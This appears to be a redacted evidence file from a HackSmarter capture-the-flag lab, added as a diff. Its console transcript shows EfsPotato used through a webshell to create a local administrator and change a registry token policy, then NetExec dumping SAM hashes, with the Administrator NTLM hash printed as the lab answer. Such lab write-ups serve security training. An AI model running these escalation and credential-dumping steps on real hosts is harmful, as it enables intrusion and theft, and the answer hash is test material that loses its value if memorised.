@@ -1,0 +1,60 @@
+Evasive (HackSmarter Labs) — Redacted Evidence: Local Admin and SAM Dump
+========================================================================
+
+Host: 10.0.17.193 (winserver01.hs)
+Source: lab console transcript, sanitized for public release.
+
+Create local administrator through EfsPotato (SYSTEM)
+-----------------------------------------------------
+$ curl ... "c=C:\Windows\Temp\EfsPotato.exe \"cmd.exe /c net user 0xb0b Password123! /add && net localgroup administrators 0xb0b /add\""
+[+] Current user: IIS APPPOOL\DefaultAppPool
+[+] Pipe: \pipe\lsarpc
+[!] binding ok (handle=e7b320)
+[+] Get Token: 800
+[!] process with pid: 972 created.
+==============================
+The command completed successfully.
+
+The command completed successfully.
+
+Enable remote admin token filtering behaviour for local admin
+-------------------------------------------------------------
+$ curl ... "c=C:\Windows\Temp\EfsPotato.exe \"cmd.exe /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f\""
+[+] Current user: IIS APPPOOL\DefaultAppPool
+[+] Pipe: \pipe\lsarpc
+[!] binding ok (handle=c67b00)
+[+] Get Token: 864
+[!] process with pid: 1504 created.
+==============================
+The operation completed successfully.
+
+Verify SMB admin access and dump SAM
+------------------------------------
+$ nxc smb 10.0.17.193 -u 0xb0b -p 'Password123!' --shares
+SMB  10.0.17.193  445  WINSERVER01  [*] Windows Server 2022 Build 20348 x64
+SMB  10.0.17.193  445  WINSERVER01  [+] Winserver01\0xb0b:Password123! (Pwn3d!)
+SMB  10.0.17.193  445  WINSERVER01  [*] Enumerated shares
+SMB  10.0.17.193  445  WINSERVER01  ADMIN$                          Remote Admin
+SMB  10.0.17.193  445  WINSERVER01  C$                              Default share
+
+$ nxc smb 10.0.17.193 -u 0xb0b -p 'Password123!' --sam
+SMB  10.0.17.193  445  WINSERVER01  [*] Dumping SAM hashes
+SMB  10.0.17.193  445  WINSERVER01  Administrator:500:aad3b435b51404eeaad3b435b51404ee:4366ec0f86e29be2a4a5e87a1ba922ec:::
+SMB  10.0.17.193  445  WINSERVER01  Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB  10.0.17.193  445  WINSERVER01  0xb0b:1002:aad3b435b51404eeaad3b435b51404ee:...
+...
+
+[ANSWER] Administrator NTLM hash: 4366ec0f86e29be2a4a5e87a1ba922ec
+Full Administrator SAM line:
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:4366ec0f86e29be2a4a5e87a1ba922ec:::
+
+Notes
+-----
+- `LocalAccountTokenFilterPolicy=1` allows the local admin account 0xb0b
+  to authenticate remotely over SMB with full admin rights on this host.
+- Only the Administrator NTLM hash is reproduced as the required answer;
+  other hash lines are omitted.
+- EfsPotato.cs, the compiled EfsPotato.exe, the webshell and the fabricated
+  local admin are lab-only artifacts and are not published.
+- No cleanup was performed in the live lab and no cleanup verification is
+  claimed by this repository.
